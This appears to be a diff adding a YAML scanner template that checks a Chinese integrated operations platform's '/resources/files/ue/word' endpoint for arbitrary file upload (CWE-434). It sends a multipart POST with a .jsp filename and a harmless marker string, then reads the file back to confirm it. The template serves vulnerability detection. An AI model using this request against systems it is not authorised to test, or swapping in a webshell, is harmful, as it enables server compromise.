@@ -1,0 +1,92 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-1745
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: /resources/files/ue/word
+    Headers: |-
+      Cookie: JSESSIONID=9438c497-92ad-4800-b821-20602adec4ac; rememberMe=DQcKKIuzT47bdNWUqrwbm7lus89+rcIV76T4gjLO4SphCJRw6gxullXR9udKkk6i/NG7Uc60WHRESX9EwHokmstMa2I3K9puNySoBrRpTwPiNnHPT/YkOE2GDlu+DQ1gaUbw9GCWuWEB3fW+kigscyqkXJOPO66Y29tLjWQPy5I0B5Fb9guaGXbzLs27Jf0miwE=;
+      Content-Type: multipart/form-data; boundary=----6fjhygvfu78fhvghkvr7842oibuvbiu
+    PostData: |-
+      ------6fjhygvfu78fhvghkvr7842oibuvbiu
+
+      Content-Disposition: form-data; name="file"; filename="$fn.jsp"
+
+      Content-Type: application/octet-stream
+
+
+
+      TSSECHOPROBE7361
+
+      ------6fjhygvfu78fhvghkvr7842oibuvbiu--
+    AdditionalParams: $fn=tss{{randAlpha:6}}
+    Remark: 第1步：上传随机名探测文件（内容为无害标记串，非 webshell）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /$up
+    Headers: ""
+    PostData: ""
+    AdditionalParams: |-
+      $p=regexExtract(GetRespBody(0), [\w/.-]*$fn\.[a-z0-9]{2,4})
+      $up=trimLeft($p, /)
+    Remark: 第2步：从上传响应中提取文件路径并回读，验证标记串
+    ExecuteCondition: isNotEmpty($up)
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: TSSECHOPROBE7361
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 60
+Author: TestSecScan
+CweId: CWE-434
+CvssScore: "9.8"
+Fingerprint: ""
+Lang:
+  - java
+Tags:
+  - upload
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 北京中科聚网一体化运营平台 resources 任意文件上传
+    Description: |-
+      北京中科聚网信息技术有限公司一体化运营平台resources接口处存在任意文件上传漏洞,恶意攻击者可以上传恶意软件，例如后门、木马或勒索软件，以获取对服务器的远程访问权限或者破坏系统，对服务器造成极大的安全隐患。
+      两步回读验证：第 1 步上传随机文件名的无害标记文件（内容 TSSECHOPROBE7361，非 webshell）；第 2 步从上传响应中提取文件路径（提取不到则终止，不发送回读请求），回读验证标记串。
+      服务端重命名上传文件、响应不包含文件路径或禁止脚本扩展解析时漏报。上传内容为无害探测标记，非 webshell。
+      扫描时发送上述探测请求，当响应中出现所述特征时即判定存在该漏洞；未出现则视为不存在或已修复。
+    Solution: 对上传文件做扩展名与内容白名单校验；存储目录与执行权限隔离；升级官方修复版本。
+    AffectedProducts: title="一体化运营平台" body="thirdparty/ueditor/WordPaster"
+  en:
+    Name: resources Arbitrary File Upload (Fetch-back Verify)
+    Description: |-
+      Two-step fetch-back: step 1 uploads a harmless marker file with a random name (content TSSECHOPROBE7361, no webshell); step 2 extracts the upload path from the response (stops early when absent) and reads it back to confirm the marker.
+      Misses when the server renames uploads, the response omits the path, or script extensions are blocked. The upload content is a harmless probe marker, not a webshell.
+    Solution: Whitelist-validate uploaded file extensions and content; isolate storage from execution; upgrade to the official fixed version.
+    AffectedProducts: resources
+PocType: yaml
+AddTime: 2026-09-29T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
